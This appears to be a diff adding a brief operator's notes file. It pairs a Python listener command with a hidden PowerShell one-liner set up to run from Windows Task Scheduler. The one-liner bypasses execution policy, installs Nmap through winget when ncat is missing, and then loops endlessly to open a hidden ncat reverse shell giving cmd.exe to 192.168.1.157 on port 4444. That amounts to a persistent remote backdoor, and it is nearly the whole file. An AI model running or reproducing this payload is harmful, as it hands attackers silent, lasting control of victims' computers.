@@ -1,0 +1,15 @@
+
+Listener: 
+rlwrap python3 server.py
+
+
+As A cmd - with /c in task scheduler:
+
+powershell -NoP -Ep Bypass -WindowStyle Hidden -Command "if (-not (Test-Path 'C:\Program Files (x86)\Nmap\ncat.exe')) { while (-not (Test-Connection -ComputerName 8.8.8.8 -Count 1 -Quiet)) { Start-Sleep -Seconds 5 }; winget install Insecure.Nmap --accept-package-agreements --accept-source-agreements | Out-Null; Start-Sleep -Seconds 60 }; while ($true) { try { $p = Start-Process -WindowStyle Hidden -FilePath 'cmd.exe' -ArgumentList '/c \"\"C:\Program Files (x86)\Nmap\ncat.exe\" 192.168.1.157 4444 -c \"cmd.exe 2>&1 /Q /K echo [%COMPUTERNAME%]\"' -PassThru; $p.WaitForExit() } catch { Start-Sleep -Seconds 5 } }"
+
+
+
+
+
+
+
